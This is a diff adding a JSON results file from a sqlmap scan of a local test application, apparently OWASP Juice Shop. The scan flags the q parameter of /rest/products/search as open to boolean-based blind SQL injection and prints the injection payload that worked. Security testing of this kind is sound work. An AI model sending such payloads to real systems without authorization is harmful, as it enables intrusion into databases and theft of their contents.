@@ -1,0 +1,29 @@
+{
+  "tool": "sqlmap_check",
+  "url": "http://localhost:3000",
+  "endpoints_found": 1,
+  "discovery": "crawl",
+  "vulnerable_endpoints": [
+    "/rest/products/search (parameter q)"
+  ],
+  "status": "completed",
+  "vulnerable": true,
+  "app_profile": "juiceshop",
+  "risk_level": "critical",
+  "endpoints_tested": 1,
+  "test_results": [
+    {
+      "url": "http://localhost:3000/rest/products/search",
+      "param": "q",
+      "method": "GET",
+      "status": "completed",
+      "vulnerable": true,
+      "verdict_line": "sqlmap identified the following injection point(s) with a total of 164 HTTP(s) requests:",
+      "payloads": [
+        "Type: boolean-based blind",
+        "Payload: q=a%' AND 3694=3694 AND 'JeeN%'='JeeN"
+      ]
+    }
+  ],
+  "note": "GET query parameters and POST form fields are both tested"
+}
